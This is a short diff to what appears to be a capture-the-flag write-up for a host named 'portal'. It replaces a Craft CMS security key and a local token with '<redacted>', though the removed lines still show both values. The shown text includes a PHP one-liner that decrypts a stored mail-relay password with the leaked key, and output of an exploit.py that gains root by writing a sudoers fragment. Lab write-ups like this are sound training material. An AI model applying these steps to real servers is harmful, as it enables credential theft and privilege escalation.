@@ -575,7 +575,7 @@ define("CRAFT_BASE_PATH", "/var/www/portal");
 require "vendor/autoload.php";
 $app = require "vendor/craftcms/cms/bootstrap/console.php";
 $blob = "u0E7OgbBeWhhPn1HajsFMDg0ZDJhNzUwZTUyNGMxYjBlZDk0MGFkZWE5MmEyMzc0ZjhmMmM4OGNiNTRiNDAzZTA2YWFjM2U5OWU2YWIzMGUPrGNmIwqUOPL3Y0gahxRF5wvwsBHdA3Pf4+d1XnQ4I3W/cqDF7Pr/58qVfPoNl5w=";
-echo $app->getSecurity()->decryptByKey(base64_decode($blob), "IGckihiFK64_lrSgJJ6QLkiPz-ow13Lr") . "\n";
+echo $app->getSecurity()->decryptByKey(base64_decode($blob), "<redacted>") . "\n";
 '
 ```
 - We can see that mailRelayPassword isn't stored as plaintext, but as ciphertext (Base64). Craft CMS uses AES-256-CBC encryption keyed with the CRAFT_SECURITY_KEY we found in the .env file
@@ -961,7 +961,7 @@ Run exploit.py and get access as Root, then grab the root flag
 aporter@portal:/tmp$ wc -l exploit.py
 219 exploit.py
 aporter@portal:/tmp$ python3 exploit.py
-[+] Local token: AA4E48ED15C7ACC6FA8DF2C217C31356
+[+] Local token: <redacted>
 [*] step 1: write sudoers fragment
     [sw] queue add 0x0000 / print HTTP 200 0x0000
     [sw] queue add 0x0000 / print HTTP 200 0x0000
